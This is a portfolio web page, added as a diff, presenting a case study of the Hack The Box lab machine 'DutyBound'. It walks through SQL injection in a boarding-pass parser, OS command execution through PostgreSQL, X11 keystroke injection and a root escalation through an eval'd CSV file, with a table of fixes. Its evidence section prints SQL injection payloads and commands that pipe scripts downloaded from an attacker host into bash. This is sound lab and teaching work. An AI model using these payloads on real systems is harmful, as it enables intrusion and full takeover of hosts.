@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="DutyBound (Hack The Box, Medium Linux) case study: BCBP SQL injection, PostgreSQL program execution, X11 keystroke injection and root eval.">
+  <title>DutyBound: Case Study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M12 2 4 6v6c0 5 3.4 8.4 8 10 4.6-1.6 8-5 8-10V6l-8-4Z"/><path d="m9 12 2 2 4-4"/></svg>
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="dutybound.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+        <li><a href="../design-system/htb-portfolio/preview.html">Design system</a></li>
+      </ul>
+    </div>
+  </header>
+
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / DutyBound</p>
+        <p class="eyebrow">Hack The Box · authorized lab engagement</p>
+        <h1>DutyBound <span class="glow">/ Medium Linux</span></h1>
+        <p class="lede">A duty-free kiosk boarding-pass parser fed attacker-controlled text into an audit SQL statement. From there a privileged database role, a shared X11 session, and a root service that evaluated a writable CSV carried the compromise all the way to host root.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/dutybound-writeup.md">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12h7M9 16h7"/></svg>
+            Technical writeup
+          </a>
+          <a class="btn btn-secondary" href="../docs/dutybound-poc.md">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="m8 8-4 4 4 4m8-8 4 4-4 4M14 4l-4 16"/></svg>
+            Proof of concept
+          </a>
+          <a class="btn btn-secondary" href="../docs/dutybound-assessment-report.md">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 5h16v14H4zM4 9h16M9 9v10"/></svg>
+            Stakeholder report
+          </a>
+        </div>
+      </div>
+    </section>
+
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Database foothold</h3><p>Built a valid IATA BCBP, confirmed SQL injection in the audit insert, and used a privileged DB role to run OS commands as <code>postgres</code>.</p><span class="tag good">postgres shell</span></article>
+          <article class="card"><h3>Kiosk user</h3><p>Injected keystrokes into the logged-in X11 session to open an <code>xterm</code> as <code>dutyfree-kiosk</code> and captured the user proof file.</p><span class="tag good">user flag</span></article>
+          <article class="card"><h3>Host root</h3><p>Wrote crafted rows into a group-writable duty-rate CSV that a root systemd unit <code>eval</code>'d, producing a SUID root shell.</p><span class="tag hot">root flag</span></article>
+        </div>
+      </div>
+    </section>
+
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups were treated as hypotheses; every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Map the application</strong><span>Full TCP scan: 22, 80, 443. TLS certificate and redirect revealed vhost <code>airsnacks.htb</code>. The self-checkout app exposed a boarding-pass verification endpoint requiring an active cart.</span></li>
+          <li class="step"><strong>Forge a boarding pass</strong><span>Used the parser's field-specific errors to build a valid 58-character BCBP plus conditional section, then confirmed a quote in the airline-use field reached PostgreSQL as a string literal.</span></li>
+          <li class="step"><strong>Exploit the audit insert</strong><span>Error-based extraction confirmed the DB user and its <code>pg_execute_server_program</code> grant. Stacked statements were accepted.</span></li>
+          <li class="step"><strong>Command execution</strong><span><code>COPY (SELECT 'x') TO PROGRAM 'curl ...'</code> produced an HTTP callback; serving a reverse-shell script yielded a shell as <code>postgres</code>.</span></li>
+          <li class="step"><strong>Cross the desktop boundary</strong><span>Display <code>:0</code> was reachable. python-Xlib XTEST sent the Openbox Ctrl+Alt+T shortcut and typed a command into the resulting kiosk-owned terminal, giving a shell as <code>dutyfree-kiosk</code>.</span></li>
+          <li class="step"><strong>Escalate to root</strong><span>The <code>pos-ops</code> group could write <code>/opt/vrs/data/duty-rates.csv</code>, which a root systemd path unit fed through <code>eval</code>. Crafted rows created a SUID root bash; the root proof file was captured and temporary artifacts removed.</span></li>
+        </ol>
+      </div>
+    </section>
+
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>BCBP airline-use field concatenated into SQL</td><td class="sev critical">Critical</td><td>Parameterized queries; validate all parsed fields.</td></tr>
+            <tr><td>Database role holds <code>pg_execute_server_program</code></td><td class="sev critical">Critical</td><td>Revoke grant; least-privilege DB roles.</td></tr>
+            <tr><td><code>COPY TO PROGRAM</code> executes OS commands as postgres</td><td class="sev critical">Critical</td><td>Remove program execution from app role; monitor daemon child processes.</td></tr>
+            <tr><td>X11 display shared with service accounts</td><td class="sev high">High</td><td>Isolate sessions; disable XTEST across trust boundaries.</td></tr>
+            <tr><td>Root unit <code>eval</code>s a group-writable CSV</td><td class="sev critical">Critical</td><td>Root-own input files; strict parsing; unprivileged service account.</td></tr>
+          </tbody>
+        </table>
+        <div class="callout"><p>Defensive lesson: the critical flaw was not one bug but a chain of trust boundaries that each assumed the previous layer would protect it.</p></div>
+      </div>
+    </section>
+
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># BCBP SQL injection and error-based extraction
+python3 bcbp.py "x'||(SELECT current_user)::int||'"
+python3 bcbp.py "x'||(SELECT pg_has_role(current_user,'pg_execute_server_program','MEMBER')::text)::int||'"
+
+# Code execution as postgres
+python3 bcbp.py "x'); COPY (SELECT 'x') TO PROGRAM 'curl -s http://&lt;tun0&gt;:8000/sql'; --"
+python3 bcbp.py "x'); COPY (SELECT 'x') TO PROGRAM 'curl -s http://&lt;tun0&gt;:8000/rev.sh | bash'; --"
+
+# X11 injection and root path (run from the postgres shell)
+curl -s http://&lt;tun0&gt;:8000/xkey.py -o /tmp/xkey.py; python3 /tmp/xkey.py
+# then, from the kiosk shell:
+curl -s http://&lt;tun0&gt;:8000/root.sh | bash
+/tmp/rootbash -p -c 'cat /root/root.txt'</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/dutybound-writeup.md">technical writeup</a> and <a href="../docs/dutybound-poc.md">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>DutyBound case study · ktito254</span><span>Authorized lab work only · © <span id="year">2026</span></span></div></footer>
+</body>
+</html>
